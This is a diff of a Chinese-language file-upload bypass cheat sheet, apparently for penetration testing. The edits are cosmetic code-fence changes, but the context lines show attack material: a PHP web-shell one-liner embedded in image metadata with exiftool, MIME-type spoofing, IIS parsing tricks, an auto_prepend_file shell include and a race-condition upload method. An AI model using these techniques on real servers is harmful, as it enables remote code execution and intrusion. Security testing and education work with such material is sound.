@@ -58,7 +58,7 @@
 
 ### 1.4 绕过技巧 - MIME/Content-Type
 
-```
+```text
 修改Content-Type为以下值即可绕过:
 image/jpeg | image/gif | image/png | image/bmp
 application/octet-stream (通用)
@@ -97,7 +97,7 @@ exiftool -Comment='<?php system($_GET["cmd"]); ?>' image.jpg
 
 ### 1.6 Web服务器解析漏洞
 
-```
+```text
 IIS 5.x/6.0:
   目录解析: /shell.asp/1.jpg     -> 解析为ASP
   文件解析: shell.asp;.jpg       -> 解析为ASP
@@ -140,7 +140,7 @@ auto_prepend_file=/var/www/html/uploads/shell.jpg
 
 ### 1.8 竞争条件利用
 
-```
+```text
 原理: 上传后删除存在时间差
 利用: 多线程上传+访问,在删除前执行恶意代码
 技巧: 恶意文件先生成一个新文件到其他位置,新文件不被清理机制删除
